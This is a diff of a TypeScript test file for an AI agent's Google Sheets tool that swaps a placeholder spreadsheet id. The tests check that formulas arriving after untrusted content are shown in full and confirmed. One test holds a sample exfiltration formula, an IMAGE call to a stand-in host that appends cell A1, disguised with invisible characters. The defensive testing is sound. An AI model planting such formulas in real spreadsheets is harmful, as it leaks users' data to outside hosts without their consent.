@@ -67,7 +67,7 @@ const APPENDED = { ok: true, json: async () => ({ updates: { updatedRange: 'Shee
 /** Said wherever a question shows a formula: the functions are examples, and the address may be built. */
 const FETCHES = 'A formula can make Google fetch an address and send data from the sheet with it. IMPORTXML, IMPORTHTML, IMPORTDATA, IMPORTFEED, IMPORTRANGE and IMAGE are examples; other functions can do it too. The address need not be written out: a formula can build it from other cells.';
 const HIDDEN = 'Writing as formulas is offered only when every formula is shown here. To write them as formulas, ask in the chat to write at most 5 at a time.';
-const PLAIN_WRITE_QUESTION = 'Overwrite range “Sheet1!B2:C3” in spreadsheet sid? This will replace existing data.';
+const PLAIN_WRITE_QUESTION = 'Overwrite range “Sheet1!B2:C3” in spreadsheet Sid_0123456789? This will replace existing data.';
 
 describe('a cell that starts like a formula', () => {
   it.each([
@@ -116,7 +116,7 @@ describe('a cell that starts like a formula', () => {
 describe('google_sheets after content from outside the chat', () => {
   beforeEach(() => { vi.clearAllMocks(); });
 
-  const write = { action: 'write' as const, spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: [['Name', FETCHING], ['=B2', 'Bob']] };
+  const write = { action: 'write' as const, spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: [['Name', FETCHING], ['=B2', 'Bob']] };
 
   it('shows each formula cell with its whole formula, and offers text first', async () => {
     const a = agent('sawUntrustedData', 'as-text');
@@ -251,7 +251,7 @@ describe('google_sheets after content from outside the chat', () => {
     expect(asked(a).options).toEqual(['as-text', 'cancel']);
     // The sentence is the question's own words, not a value set apart.
     expect(promptSegments(asked(a).prompt).filter((s) => s.kind === 'value').map((s) => s.text))
-      .toEqual(['A1', 'sid', '6', 'A1', '=1', 'B1', '=2', 'C1', '=3', 'D1', '=4', 'E1', '=5', '1']);
+      .toEqual(['A1', 'Sid_0123456789', '6', 'A1', '=1', 'B1', '=2', 'C1', '=3', 'D1', '=4', 'E1', '=5', '1']);
   });
 
   it('names in its sentence the number of formulas it shows', () => {
@@ -279,10 +279,10 @@ describe('google_sheets after content from outside the chat', () => {
   it('asks the same for an append, naming the cells by their place among the new rows', async () => {
     const a = agent('sawUntrustedData', 'as-text');
     mockFetch.mockResolvedValueOnce(APPENDED);
-    const result = await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'sid', range: 'Sheet1!A:B', values: [['x', FETCHING]] }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!A:B', values: [['x', FETCHING]] }, a);
     expect(result).toContain('Data appended');
     expect(asked(a).options).toEqual(['as-text', 'as-formulas', 'cancel']);
-    expect(flattenPrompt(asked(a).prompt).split('\n')[0]).toBe('Add rows to range “Sheet1!A:B” in spreadsheet sid? Nothing is overwritten.');
+    expect(flattenPrompt(asked(a).prompt).split('\n')[0]).toBe('Add rows to range “Sheet1!A:B” in spreadsheet Sid_0123456789? Nothing is overwritten.');
     expect(flattenPrompt(asked(a).prompt).split('\n').at(-1)).toBe(`1st new row, 2nd value: ${FETCHING}`);
     expect(sentValues()).toEqual([['x', `'${FETCHING}`]]);
   });
@@ -290,9 +290,9 @@ describe('google_sheets after content from outside the chat', () => {
   it('asks an append as adding rows, not as overwriting, before any content from outside', async () => {
     const a = agent('none', 'confirm');
     mockFetch.mockResolvedValueOnce(APPENDED);
-    await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'sid', range: 'Sheet1!A:B', values: [['x', FETCHING]] }, a);
+    await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!A:B', values: [['x', FETCHING]] }, a);
     expect(asked(a).options).toEqual(['confirm', 'cancel']);
-    expect(flattenPrompt(asked(a).prompt)).toBe('Add rows to range “Sheet1!A:B” in spreadsheet sid? Nothing is overwritten.');
+    expect(flattenPrompt(asked(a).prompt)).toBe('Add rows to range “Sheet1!A:B” in spreadsheet Sid_0123456789? Nothing is overwritten.');
     expect(sentUrl()).toContain('insertDataOption=INSERT_ROWS');
   });
 
@@ -301,7 +301,7 @@ describe('google_sheets after content from outside the chat', () => {
 describe('google_sheets format after content from outside the chat', () => {
   beforeEach(() => { vi.clearAllMocks(); });
 
-  const PLAIN_FORMAT_QUESTION = 'Apply batch changes to spreadsheet sid? Formatting requests can delete or overwrite cells and sheets.';
+  const PLAIN_FORMAT_QUESTION = 'Apply batch changes to spreadsheet Sid_0123456789? Formatting requests can delete or overwrite cells and sheets.';
   const NOTE_ONE = `This chat has read content from outside lynox, such as a web page, an email or a file. 1 of these requests can write cell content or a rule, or change what a reader sees in a cell or sheet, such as a number pattern, a link, the text direction or hidden rows. Content and rules can hold a formula, which Google runs on its side. ${FETCHES} The request is shown in full:`;
   const APPLIED = { ok: true, json: async () => ({ replies: [{}, {}] }) };
   const RANGE = { sheetId: 0, startRowIndex: 0, endRowIndex: 1 };
@@ -315,7 +315,7 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('shows a request that writes a formula in full, with its range and content', async () => {
     const a = agent('sawUntrustedData', 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [FORMULA_CELLS] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [FORMULA_CELLS] }, a);
     expect(asked(a).options).toEqual(['confirm', 'cancel']);
     expect(flattenPrompt(asked(a).prompt)).toBe([PLAIN_FORMAT_QUESTION, '', NOTE_ONE, `updateCells: ${JSON.stringify(FORMULA_CELLS.updateCells)}`].join('\n'));
     // The request is a value, set apart from the question's own words.
@@ -326,7 +326,7 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('asks the whole batch when a pure formatting request comes with one that writes cells, and sends nothing on no', async () => {
     const a = agent('sawUntrustedData', 'cancel');
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [BORDERS, FORMULA_CELLS] }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [BORDERS, FORMULA_CELLS] }, a);
     expect(result).toBe('Action cancelled by user.');
     expect(mockFetch).not.toHaveBeenCalled();
     expect(a.promptUser).toHaveBeenCalledTimes(1);
@@ -336,21 +336,21 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('sends every request of the batch as given when the owner says yes', async () => {
     mockFetch.mockResolvedValueOnce(APPLIED);
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [BORDERS, FORMULA_CELLS] }, agent('sawUntrustedData', 'confirm'));
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [BORDERS, FORMULA_CELLS] }, agent('sawUntrustedData', 'confirm'));
     expect(sentRequests()).toEqual([BORDERS, FORMULA_CELLS]);
   });
 
   it('shows a request type it does not know, as one that may write cells', async () => {
     const a = agent('sawUntrustedData', 'cancel');
     const made = { setSomethingNew: { range: RANGE, value: FETCHING } };
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [made] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [made] }, a);
     expect(flattenPrompt(asked(a).prompt).split('\n').at(-1)).toBe(`setSomethingNew: ${JSON.stringify(made.setSomethingNew)}`);
   });
 
   it('counts the requests it shows, and keeps each on one line', async () => {
     const a = agent('sawUntrustedData', 'cancel');
     const paste = { pasteData: { coordinate: { sheetId: 0 }, data: `a,${FETCHING}\nB1: harmless`, delimiter: ',' } };
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [paste, FORMULA_CELLS, 'odd'] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [paste, FORMULA_CELLS, 'odd'] }, a);
     const lines = flattenPrompt(asked(a).prompt).split('\n');
     expect(lines[2]).toContain('3 of these requests can write cell content or a rule');
     expect(lines[2]).toMatch(/These 3 requests are shown in full:$/);
@@ -369,7 +369,7 @@ describe('google_sheets format after content from outside the chat', () => {
     ['a condition rule', { addConditionalFormatRule: { rule: { ranges: [RANGE], booleanRule: { condition: { type: 'CUSTOM_FORMULA', values: [{ userEnteredValue: FETCHING }] } } } } }],
   ])('shows a repeatCell or request with %s', async (_label, request) => {
     const a = agent('sawUntrustedData', 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [request] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [request] }, a);
     expect(flattenPrompt(asked(a).prompt)).toContain(NOTE_ONE);
   });
 
@@ -384,7 +384,7 @@ describe('google_sheets format after content from outside the chat', () => {
   ])('asks as always for %s', async (_label, requests) => {
     const a = agent('sawUntrustedData', 'confirm');
     mockFetch.mockResolvedValueOnce(APPLIED);
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: requests }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: requests }, a);
     expect(asked(a).options).toEqual(['confirm', 'cancel']);
     expect(flattenPrompt(asked(a).prompt)).toBe(PLAIN_FORMAT_QUESTION);
     expect(sentRequests()).toEqual(requests);
@@ -412,7 +412,7 @@ describe('google_sheets format after content from outside the chat', () => {
     ['rows hidden beside a size', { updateDimensionProperties: { range: { sheetId: 0, dimension: 'ROWS' }, properties: { pixelSize: 3, hiddenByUser: true }, fields: 'pixelSize' } }],
   ])('shows a request with %s', async (_label, request) => {
     const a = agent('sawUntrustedData', 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [request] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [request] }, a);
     expect(flattenPrompt(asked(a).prompt)).toContain(NOTE_ONE);
   });
 
@@ -425,13 +425,13 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('asks with a request whose line is exactly the longest a question shows', async () => {
     const a = agent('sawUntrustedData', 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [cellsOfLine(FORMAT_LINE_MAX)] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [cellsOfLine(FORMAT_LINE_MAX)] }, a);
     expect(flattenPrompt(asked(a).prompt).split('\n').at(-1)).toHaveLength(FORMAT_LINE_MAX);
   });
 
   it('refuses a request one character longer than a question shows, without asking or shortening it, and says how to split', async () => {
     const a = agent('sawUntrustedData', 'Yes');
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [BORDERS, cellsOfLine(FORMAT_LINE_MAX + 1)] }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [BORDERS, cellsOfLine(FORMAT_LINE_MAX + 1)] }, a);
     expect(result).toContain(`one question shows at most ${FORMAT_REQUESTS_SHOWN}, each at most ${FORMAT_LINE_MAX} characters.`);
     expect(result).toContain('Split it');
     expect(a.promptUser).not.toHaveBeenCalled();
@@ -442,7 +442,7 @@ describe('google_sheets format after content from outside the chat', () => {
     const a = agent('sawUntrustedData', 'cancel');
     const wide = String.fromCodePoint(0x1f600);
     const request = cellsOfLine(FORMAT_LINE_MAX - 10, wide.repeat(10)) as { updateCells: unknown };
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [request] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [request] }, a);
     expect(a.promptUser).toHaveBeenCalledTimes(1);
     const line = flattenPrompt(asked(a).prompt).split('\n').at(-1)!;
     expect([...line]).toHaveLength(FORMAT_LINE_MAX);
@@ -451,20 +451,20 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('counts an unseen character by its escape, so it can push a line past what a question shows', async () => {
     const a = agent('sawUntrustedData', 'Yes');
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [cellsOfLine(FORMAT_LINE_MAX - 1, String.fromCharCode(0x200b))] }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [cellsOfLine(FORMAT_LINE_MAX - 1, String.fromCharCode(0x200b))] }, a);
     expect(result).toContain('Split it');
     expect(a.promptUser).not.toHaveBeenCalled();
   });
 
   it('asks with as many requests that write cells as a question shows', async () => {
     const a = agent('sawUntrustedData', 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN }, () => FORMULA_CELLS) }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN }, () => FORMULA_CELLS) }, a);
     expect(flattenPrompt(asked(a).prompt)).toContain(`${FORMAT_REQUESTS_SHOWN} of these requests can write cell content`);
   });
 
   it('refuses one request that writes cells more than a question shows, without asking', async () => {
     const a = agent('sawUntrustedData', 'Yes');
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN + 1 }, () => FORMULA_CELLS) }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN + 1 }, () => FORMULA_CELLS) }, a);
     expect(result).toContain(`This call has ${FORMAT_REQUESTS_SHOWN + 1} such request(s)`);
     expect(a.promptUser).not.toHaveBeenCalled();
     expect(mockFetch).not.toHaveBeenCalled();
@@ -474,7 +474,7 @@ describe('google_sheets format after content from outside the chat', () => {
     const a = agent('sawUntrustedData', 'confirm');
     mockFetch.mockResolvedValueOnce(APPLIED);
     const hidden = { updateCells: { range: RANGE, rows: [{ values: [{ userEnteredValue: { formulaValue: '=IMAGE("https://ok.example/\u202e?d="&A1)\u200b\u00a0' } }] }], fields: 'userEnteredValue' } };
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [hidden] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [hidden] }, a);
     const line = flattenPrompt(asked(a).prompt).split('\n').at(-1)!;
     expect(line).toContain('ok.example/\\u202e?d=');
     expect(line).toContain('A1)\\u200b\\u00a0');
@@ -484,7 +484,7 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('writes a line break and a direction character in a type name as escapes, so the name cannot draw a line', async () => {
     const a = agent('sawUntrustedData', 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [{ 'x\nupdateBorders\u202e': {} }] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [{ 'x\nupdateBorders\u202e': {} }] }, a);
     const lines = flattenPrompt(asked(a).prompt).split('\n');
     expect(lines.at(-1)).toBe('x\\u000aupdateBorders\\u202e: {}');
     expect(lines).toHaveLength(4);
@@ -492,7 +492,7 @@ describe('google_sheets format after content from outside the chat', () => {
 
   it('refuses requests that are not a list, before asking', async () => {
     const a = agent('sawUntrustedData', 'Yes');
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: { updateCells: {} } as unknown as unknown[] }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: { updateCells: {} } as unknown as unknown[] }, a);
     expect(result).toBe('Error: "format_requests" must be an array of batchUpdate requests.');
     expect(a.promptUser).not.toHaveBeenCalled();
     expect(mockFetch).not.toHaveBeenCalled();
@@ -501,19 +501,19 @@ describe('google_sheets format after content from outside the chat', () => {
   it('asks as always, before any content from outside, even for a request that writes a formula', async () => {
     const a = agent('none', 'confirm');
     mockFetch.mockResolvedValueOnce(APPLIED);
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [FORMULA_CELLS] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [FORMULA_CELLS] }, a);
     expect(flattenPrompt(asked(a).prompt)).toBe(PLAIN_FORMAT_QUESTION);
     expect(sentRequests()).toEqual([FORMULA_CELLS]);
   });
 
   it.each(['sawExternalContentTool', 'conversationSawUntrusted'] as const)('counts content from outside by %s as well', async (taint) => {
     const a = agent(taint, 'cancel');
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [FORMULA_CELLS] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [FORMULA_CELLS] }, a);
     expect(flattenPrompt(asked(a).prompt)).toContain(NOTE_ONE);
   });
 
   it('refuses in a run nobody watches, and sends nothing', async () => {
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [FORMULA_CELLS] }, agent('sawUntrustedData'));
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [FORMULA_CELLS] }, agent('sawUntrustedData'));
     expect(result).toContain('requires user confirmation');
     expect(mockFetch).not.toHaveBeenCalled();
   });
@@ -533,9 +533,9 @@ describe('google_sheets after content from outside the chat, asked in German', (
 
   it('asks about formulas in German, the formulas and their cells as they are', async () => {
     const a = agentDe('cancel');
-    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: [['Name', FETCHING], ['=B2', 'Bob']] }, a);
+    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: [['Name', FETCHING], ['=B2', 'Bob']] }, a);
     expect(flattenPrompt(asked(a).prompt)).toBe([
-      'Bereich „Sheet1!B2:C3“ in Tabelle sid überschreiben? Die Daten dort werden ersetzt.',
+      'Bereich „Sheet1!B2:C3“ in Tabelle Sid_0123456789 überschreiben? Die Daten dort werden ersetzt.',
       '',
       `${HEAD_DE('2 dieser Zellen beginnen wie eine Formel')} ${FETCHES_DE}`,
       `C2: ${FETCHING}`,
@@ -545,13 +545,13 @@ describe('google_sheets after content from outside the chat, asked in German', (
 
   it('says "1 dieser Zellen beginnt" for one cell', async () => {
     const a = agentDe('cancel');
-    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'A1', values: [['=B2']] }, a);
+    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'A1', values: [['=B2']] }, a);
     expect(flattenPrompt(asked(a).prompt).split('\n')[2]).toBe(`${HEAD_DE('1 dieser Zellen beginnt wie eine Formel')} ${FETCHES_DE}`);
   });
 
   it('counts the rest in German and names the button it leaves out by its German label', async () => {
     const a = agentDe('cancel');
-    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'A1', values: [['=1', '=2', '=3', '=4', '=5', '=6', '=7']] }, a);
+    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'A1', values: [['=1', '=2', '=3', '=4', '=5', '=6', '=7']] }, a);
     expect(flattenPrompt(asked(a).prompt).split('\n').slice(-2)).toEqual(['und 2 weitere', HIDDEN_DE]);
     // The options are the keys, in every language; the page words them.
     expect(asked(a).options).toEqual(['as-text', 'cancel']);
@@ -560,23 +560,23 @@ describe('google_sheets after content from outside the chat, asked in German', (
 
   it('names a cell by its place in German when the range names no first cell', async () => {
     const a = agentDe('cancel');
-    await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'sid', range: 'Sheet1', values: [['x', '=B2']] }, a);
+    await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1', values: [['x', '=B2']] }, a);
     expect(flattenPrompt(asked(a).prompt).split('\n').at(-1)).toBe('1. neue Zeile, 2. Wert: =B2');
     const b = agentDe('cancel');
-    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'Sheet1', values: [['=B2']] }, b);
+    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1', values: [['=B2']] }, b);
     expect(flattenPrompt(asked(b).prompt).split('\n').at(-1)).toBe('1. Zeile, 1. Wert: =B2');
   });
 
   it('writes as text on the same key as in English', async () => {
     mockFetch.mockResolvedValueOnce(WRITTEN);
-    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: [['Name', FETCHING]] }, agentDe('as-text'));
+    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: [['Name', FETCHING]] }, agentDe('as-text'));
     expect(sentValues()).toEqual([['Name', `'${FETCHING}`]]);
   });
 
   it('writes the formulas as they are on "as-formulas", as in English', async () => {
     mockFetch.mockResolvedValueOnce(WRITTEN);
     const a = agentDe('as-formulas');
-    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: [['Name', FETCHING]] }, a);
+    await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: [['Name', FETCHING]] }, a);
     // Asked, with the option offered: the formula went out because of the answer.
     expect(asked(a).options).toEqual(['as-text', 'as-formulas', 'cancel']);
     expect(sentValues()).toEqual([['Name', FETCHING]]);
@@ -585,7 +585,7 @@ describe('google_sheets after content from outside the chat, asked in German', (
   it('refuses a format batch too large to show in English, the same words as for an English question', async () => {
     const range = { sheetId: 0, startRowIndex: 0, endRowIndex: 1 };
     const cells = { updateCells: { range, rows: [{ values: [{ userEnteredValue: { formulaValue: FETCHING } }] }], fields: 'userEnteredValue' } };
-    const batch = { action: 'format' as const, spreadsheet_id: 'sid', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN + 1 }, () => cells) };
+    const batch = { action: 'format' as const, spreadsheet_id: 'Sid_0123456789', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN + 1 }, () => cells) };
     const de = await createSheetsTool(auth).handler(batch, agentDe('confirm'));
     const en = await createSheetsTool(auth).handler(batch, agent('sawUntrustedData', 'confirm'));
     expect(de).toBe(en);
@@ -598,9 +598,9 @@ describe('google_sheets after content from outside the chat, asked in German', (
     const range = { sheetId: 0, startRowIndex: 0, endRowIndex: 1 };
     const borders = { updateBorders: { range, top: { style: 'SOLID' } } };
     const cells = { updateCells: { range, rows: [{ values: [{ userEnteredValue: { formulaValue: FETCHING } }] }], fields: 'userEnteredValue' } };
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [borders, cells, 'odd'] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [borders, cells, 'odd'] }, a);
     expect(flattenPrompt(asked(a).prompt)).toBe([
-      'Tabelle sid formatieren? Formatierungen können Zellen und Blätter löschen oder überschreiben.',
+      'Tabelle Sid_0123456789 formatieren? Formatierungen können Zellen und Blätter löschen oder überschreiben.',
       '',
       `Dieser Chat hat Inhalt von aussen gelesen, etwa eine Webseite, eine E-Mail oder eine Datei. 2 dieser Anfragen können Zellinhalt oder eine Regel schreiben oder ändern, was jemand in einer Zelle oder einem Blatt sieht, etwa ein Zahlenformat, einen Link, die Schreibrichtung oder ausgeblendete Zeilen. Inhalt und Regeln können eine Formel enthalten, die Google bei sich ausführt. ${FETCHES_DE} Diese 2 Anfragen stehen hier vollständig:`,
       `updateCells: ${JSON.stringify(cells.updateCells)}`,
@@ -615,7 +615,7 @@ describe('google_sheets after content from outside the chat, asked in German', (
     const range = { sheetId: 0, startRowIndex: 0, endRowIndex: 1 };
     const b1 = { updateBorders: { range, top: { style: 'SOLID' } } };
     const b2 = { mergeCells: { range, mergeType: 'MERGE_ALL' } };
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [b1, b2, 'odd'] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [b1, b2, 'odd'] }, a);
     const text = flattenPrompt(asked(a).prompt);
     expect(text).toContain('1 dieser Anfragen kann Zellinhalt oder eine Regel schreiben');
     expect(text).toContain('Die Anfrage steht hier vollständig:');
@@ -628,8 +628,8 @@ describe('google_sheets for someone the owner let in, after content from outside
 
   const MANDATE: RequestPrincipal = { kind: 'mandate', email: 'helper@example.org', mandateId: 'TEST-MANDATE-1' };
   const ONLY_OWNER = '“Write as formulas” is not offered here: after content from outside, only the owner of this instance can have formulas written. If they should be formulas, ask the owner.';
-  const write = { action: 'write' as const, spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: [['Name', FETCHING], ['=B2', 'Bob']] };
-  const append = { action: 'append' as const, spreadsheet_id: 'sid', range: 'Sheet1!A:B', values: [['Carol', FETCHING]] };
+  const write = { action: 'write' as const, spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: [['Name', FETCHING], ['=B2', 'Bob']] };
+  const append = { action: 'append' as const, spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!A:B', values: [['Carol', FETCHING]] };
   const RANGE = { sheetId: 0, startRowIndex: 0, endRowIndex: 1 };
   const BORDERS = { updateBorders: { range: RANGE, top: { style: 'SOLID' } } };
   const FORMULA_CELLS = { updateCells: { range: RANGE, rows: [{ values: [{ userEnteredValue: { formulaValue: FETCHING } }] }], fields: 'userEnteredValue' } };
@@ -681,7 +681,7 @@ describe('google_sheets for someone the owner let in, after content from outside
 
   it('refuses a format call with a request that writes cell content, without asking or sending', async () => {
     const a = agent('sawUntrustedData', 'confirm', MANDATE);
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [BORDERS, FORMULA_CELLS] }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [BORDERS, FORMULA_CELLS] }, a);
     expect(result).toBe(MANDATE_FORMAT_REFUSAL);
     expect(a.promptUser).not.toHaveBeenCalled();
     expect(mockFetch).not.toHaveBeenCalled();
@@ -689,7 +689,7 @@ describe('google_sheets for someone the owner let in, after content from outside
 
   it('refuses more content-writing requests than a question shows with its own text, not with advice to split', async () => {
     const a = agent('sawUntrustedData', 'confirm', MANDATE);
-    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN + 1 }, () => FORMULA_CELLS) }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: Array.from({ length: FORMAT_REQUESTS_SHOWN + 1 }, () => FORMULA_CELLS) }, a);
     expect(result).toBe(MANDATE_FORMAT_REFUSAL);
     expect(a.promptUser).not.toHaveBeenCalled();
     expect(mockFetch).not.toHaveBeenCalled();
@@ -698,7 +698,7 @@ describe('google_sheets for someone the owner let in, after content from outside
   it('asks a pure formatting call as always and sends it', async () => {
     const a = agent('sawUntrustedData', 'confirm', MANDATE);
     mockFetch.mockResolvedValueOnce(APPLIED);
-    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'sid', format_requests: [BORDERS] }, a);
+    await createSheetsTool(auth).handler({ action: 'format', spreadsheet_id: 'Sid_0123456789', format_requests: [BORDERS] }, a);
     expect(a.promptUser).toHaveBeenCalledTimes(1);
     expect(asked(a).options).toEqual(['confirm', 'cancel']);
     expect(mockFetch).toHaveBeenCalledTimes(1);
@@ -724,16 +724,16 @@ describe('the trail target of a Sheets write (ToolEntry.outwardWriteTarget)', ()
   const target = (input: Record<string, unknown>): string | null => createSheetsTool(() => null).outwardWriteTarget!(input as never);
 
   it('names the spreadsheet and the range of a write and an append, never a value', () => {
-    expect(target({ action: 'write', spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: [['secret-cell', FETCHING]] })).toBe('spreadsheet=sid range=Sheet1!B2:C3');
-    expect(target({ action: 'append', spreadsheet_id: 'sid', range: 'Sheet1!A:B', values: [['secret-cell']] })).toBe('spreadsheet=sid range=Sheet1!A:B');
+    expect(target({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: [['secret-cell', FETCHING]] })).toBe('spreadsheet=Sid_0123456789 range=Sheet1!B2:C3');
+    expect(target({ action: 'append', spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!A:B', values: [['secret-cell']] })).toBe('spreadsheet=Sid_0123456789 range=Sheet1!A:B');
   });
 
   it('names the spreadsheet of a format call, never a request', () => {
-    expect(target({ action: 'format', spreadsheet_id: 'sid', range: 'ignored', format_requests: [{ updateCells: { rows: [{ values: [{ userEnteredValue: { stringValue: 'secret-cell' } }] }] } }] })).toBe('spreadsheet=sid');
+    expect(target({ action: 'format', spreadsheet_id: 'Sid_0123456789', range: 'ignored', format_requests: [{ updateCells: { rows: [{ values: [{ userEnteredValue: { stringValue: 'secret-cell' } }] }] } }] })).toBe('spreadsheet=Sid_0123456789');
   });
 
   it('names nothing for a read, a create, or a write without a spreadsheet', () => {
-    expect(target({ action: 'read', spreadsheet_id: 'sid', range: 'A1' })).toBeNull();
+    expect(target({ action: 'read', spreadsheet_id: 'Sid_0123456789', range: 'A1' })).toBeNull();
     expect(target({ action: 'create', title: 'Budget' })).toBeNull();
     expect(target({ action: 'write', values: [['x']] })).toBeNull();
   });
@@ -774,8 +774,8 @@ describe('values that are not rows of cells', () => {
   const nested = [[['2026-12-04', FETCHING]]];
 
   it.each([
